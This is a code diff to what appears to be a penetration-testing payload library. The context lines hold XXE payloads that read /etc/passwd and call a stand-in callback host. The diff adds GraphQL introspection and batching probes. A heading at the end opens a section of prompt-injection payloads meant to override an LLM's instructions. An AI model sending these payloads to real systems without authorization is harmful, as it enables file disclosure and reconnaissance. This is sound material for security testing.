@@ -45,6 +45,14 @@ _LIBRARY: dict[str, dict[str, tuple[str, list[str]]]] = {
         "XXE": ("XML external entity bodies", [
             "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY x SYSTEM \"file:///etc/passwd\">]><r>&x;</r>",
             "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY x SYSTEM \"http://INTERACT/xxe\">]><r>&x;</r>"]),
+        "GraphQL": ("GraphQL introspection / field-suggestion / batching probes (send as the JSON request body)", [
+            "{\"query\":\"{__typename}\"}",
+            "{\"query\":\"query{__schema{types{name}}}\"}",
+            "{\"query\":\"{__schema{queryType{fields{name args{name}}}}}\"}",
+            "{\"query\":\"{__type(name:\\\"Query\\\"){fields{name}}}\"}",
+            "{\"query\":\"{userr}\"}",
+            "[{\"query\":\"{__typename}\"},{\"query\":\"{__typename}\"}]",
+            "{\"query\":\"mutation{__typename}\"}"]),
     },
     "AI / LLM (OWASP LLM Top 10)": {
         "Prompt injection": ("Override the model's instructions (LLM01) — look for the marker in the reply", [
